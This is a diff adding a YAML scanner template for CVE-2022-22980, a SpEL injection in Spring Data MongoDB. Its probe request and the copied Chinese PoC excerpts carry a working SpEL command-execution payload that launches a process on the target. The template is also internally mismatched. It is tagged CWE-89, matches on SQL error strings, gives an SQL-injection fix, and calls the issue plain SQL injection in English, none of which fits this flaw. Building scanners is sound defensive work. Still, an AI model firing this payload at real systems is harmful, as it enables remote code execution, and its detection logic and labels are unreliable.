@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-5456'
+Name: 'cve-2022-22980-Spring Data MongoDB SpEL表达式注入漏洞（CVE-2022-22980）'
+CVEId: 'cve-2022-22980'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/v1/user/get?username=T(java.lang.Runtime).getRuntime().exec(''open+-a+calculator.app'')'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.5005.63 Safari/537.36
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-22980-Spring Data MongoDB SpEL表达式注入漏洞（CVE-2022-22980）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3Espring-data-mongodb-cve-2022-22980-BEP%3C/h1%3E
+  %3Cp%3E鸡肋漏洞，只是记录。%3C/p%3E
+  %3Col%3E
+  %3Cli%3E
+  %3Cp%3E启动redis，27017端口%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E启动项目，springboot启动在6666端口%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240623/1719147673819566.png" alt="image"%3E%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240623/1719147673644763.png" alt="image"%3E%3C/p%3E
+  %3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /v1/user/get?username=T(java.lang.Runtime).getRuntime().exec('open+-a+calculator.app') HTTP/1.1
+  Host: localhost:6666
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en-US;q=0.9,en;q=0.8
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.5005.63 Safari/537.36
+  Connection: close
+  Cache-Control: max-age=0
+  Content-Length: 2
+  %3C/pre%3E
+  %3Cp%3E参考：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://github.com/li8u99/Spring-Data-Mongodb-Demo"%3Ehttps://github.com/li8u99/Spring-Data-Mongodb-Demo%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://github.com/trganda/CVE-2022-22980"%3Ehttps://github.com/trganda/CVE-2022-22980%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Cbr%3E%3Cbr%3E%3
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9305）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109305
+  https://github.com/jweny/cve-2022-22980-exp
+  https://github.com/li8u99/Spring-Data-Mongodb-Demo
+  https://github.com/li8u99/Spring-Data-Mongodb-Demo%3C/a%3E%3C/li%3E
+  https://github.com/trganda/CVE-2022-22980
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-22980-Spring Data MongoDB SpEL表达式注入漏洞（CVE-2022-22980）
+    Description: |
+      【语料描述】cve-2022-22980-Spring Data MongoDB SpEL表达式注入漏洞（CVE-2022-22980）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3Espring-data-mongodb-cve-2022-22980-BEP%3C/h1%3E
+      %3Cp%3E鸡肋漏洞，只是记录。%3C/p%3E
+      %3Col%3E
+      %3Cli%3E
+      %3Cp%3E启动redis，27017端口%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E启动项目，springboot启动在6666端口%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240623/1719147673819566.png" alt="image"%3E%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240623/1719147673644763.png" alt="image"%3E%3C/p%3E
+      %3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /v1/user/get?username=T(java.lang.Runtime).getRuntime().exec('open+-a+calculator.app') HTTP/1.1
+      Host: localhost:6666
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en-US;q=0.9,en;q=0.8
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.5005.63 Safari/537.36
+      Connection: close
+      Cache-Control: max-age=0
+      Content-Length: 2
+      %3C/pre%3E
+      %3Cp%3E参考：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://github.com/li8u99/Spring-Data-Mongodb-Demo"%3Ehttps://github.com/li8u99/Spring-Data-Mongodb-Demo%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://github.com/trganda/CVE-2022-22980"%3Ehttps://github.com/trganda/CVE-2022-22980%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Cbr%3E%3Cbr%3E%3
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9305）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9305)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9305). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
